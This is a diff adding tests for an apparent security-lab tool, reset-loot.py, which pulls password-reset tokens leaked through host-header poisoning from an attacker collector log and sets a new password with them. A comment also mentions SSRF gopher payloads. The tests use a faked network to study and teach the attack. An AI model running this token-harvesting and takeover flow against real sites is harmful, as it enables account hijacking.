@@ -611,6 +611,75 @@ test("an unreachable portal is one line, never a stack trace", { skip: !hasPytho
   }
 });
 
+// The A04 tool reset-loot.py (R13, P5): the newest reset token the collector caught for a mode, then the new password
+// through it. Short enough to cat; A07's PORTAL stays as it is (above). The network is faked here: a harness replaces
+// portal_reset's one request function, so the test sees what would be fetched and posted.
+const LOOT_HARNESS = `
+import json, os, runpy, sys
+path, log = sys.argv[1], sys.argv[2]
+sys.path.insert(0, os.path.dirname(path))
+sys.argv = [path] + sys.argv[3:]
+import portal_reset
+def fake(browser, url, form=None):
+    if form is None:
+        print("GET " + url)
+        return 200, {}, log
+    print("POST " + url + " " + json.dumps(form, sort_keys=True))
+    return 200, {}, "<p>Your password has been changed. Anyone signed in with the old one has been signed out.</p>"
+portal_reset._open = fake
+runpy.run_path(path, run_name="__main__")
+`;
+const loot = (log: string, argv: string[]) => spawnSync("python3", ["-I", "-c", LOOT_HARNESS, tool("reset-loot.py"), log, ...argv], { encoding: "utf8", timeout: 30_000 });
+const hex = (c: string) => c.repeat(64);
+const oobLine = (mode: string, token: string, variant = "reset-host-poisoning") =>
+  `2026-12-06T10:00:00Z GET /oob/${mode}/v/${variant}/${mode}/reset/choose?token=${token} from=10.68.0.14 ua=[Mozilla/5.0 HeadlessChrome/159] auth=[]`;
+
+test("reset-loot.py is short enough to cat once, runs isolated, and portal_reset.py names the collector's log", () => {
+  const src = readFileSync(tool("reset-loot.py"), "utf8");
+  assert.ok(src.startsWith("#!/usr/bin/python3 -I\n"));
+  assert.ok(src.trimEnd().split("\n").length <= 15, "at most 15 lines");
+  assert.ok(!/\bsubprocess|os\.system|eval\(|exec\(/.test(src), "runs no other program");
+  const lib = readFileSync(tool("portal_reset.py"), "utf8");
+  assert.match(lib, /COLLECTOR_LOG = "http:\/\/10\.68\.0\.20:8000\/log\.txt"/);
+  assert.match(lib, /PORTAL_V = "http:\/\/portal:3000\/v\/%s\/%s\/"/);
+});
+
+test("reset-loot.py takes the newest token of its own mode and lesson, and chooses the password through it", { skip: !hasPython && "python3 missing" }, () => {
+  const log = [oobLine("naive", hex("1")), oobLine("vulnerable", hex("2")), oobLine("naive", hex("3")), oobLine("naive", hex("4"), "other-lesson"), "2026-12-06T10:00:01Z GET /c?x=1"].join("\n") + "\n";
+  const r = loot(log, ["naive", "taken-over-4"]);
+  assert.equal(r.status, 0, r.stderr);
+  assert.equal(r.stderr, "");
+  assert.deepEqual(r.stdout.trimEnd().split("\n"), [
+    "GET http://10.68.0.20:8000/log.txt",
+    `POST http://portal:3000/v/reset-host-poisoning/naive/reset/choose {"secret": "taken-over-4", "token": "${hex("3")}"}`,
+    "token 33333333… → Your password has been changed.",
+  ]);
+  const v = loot(log, ["vulnerable", "taken-over-4"]);
+  assert.match(v.stdout, /^token 22222222… → Your password has been changed\.$/m);
+});
+
+test("reset-loot.py says in one line that the collector caught no token for the mode", { skip: !hasPython && "python3 missing" }, () => {
+  for (const log of ["", `${oobLine("vulnerable", hex("a"))}\n`, `${oobLine("naive", "abc")}\n`]) {
+    const r = loot(log, ["naive", "taken-over-4"]);
+    assert.equal(r.status, 1, r.stdout + r.stderr);
+    assert.equal(r.stderr, "reset-loot.py: no token for naive in the collector's log\n");
+    assert.doesNotMatch(r.stdout, /POST/, "nothing is posted");
+  }
+});
+
+test("reset-loot.py refuses a bad command line with its usage, before any request", { skip: !hasPython && "python3 missing" }, () => {
+  for (const argv of [[], ["naive"], ["other", "x"], ["naive", ""], ["naive", "a b"], ["naive", "x".repeat(65)], ["naive", "a", "b"]]) {
+    const r = py("reset-loot.py", argv);
+    assert.notEqual(r.status, 0, argv.join(" "));
+    assert.equal(r.stderr, "usage: reset-loot.py <mode> <new password>\n", argv.join(" "));
+  }
+  // On the host the lab's names do not resolve: one line, never a stack trace.
+  const r = py("reset-loot.py", ["naive", "taken-over-4"]);
+  assert.notEqual(r.status, 0);
+  assert.match(r.stderr, /^reset-loot\.py: /);
+  assert.doesNotMatch(r.stderr, /Traceback/);
+});
+
 // The A10 tools: gopher-url.py builds a payload and sends nothing; sweep.py runs ffuf on the stack
 // (a10-ssrf-port-scan.test.ts), so here only its refusals before any request.
 test("gopher-url.py spells each command with CRLF, percent-encoded, and ends with QUIT", { skip: !hasPython && "python3 missing" }, () => {
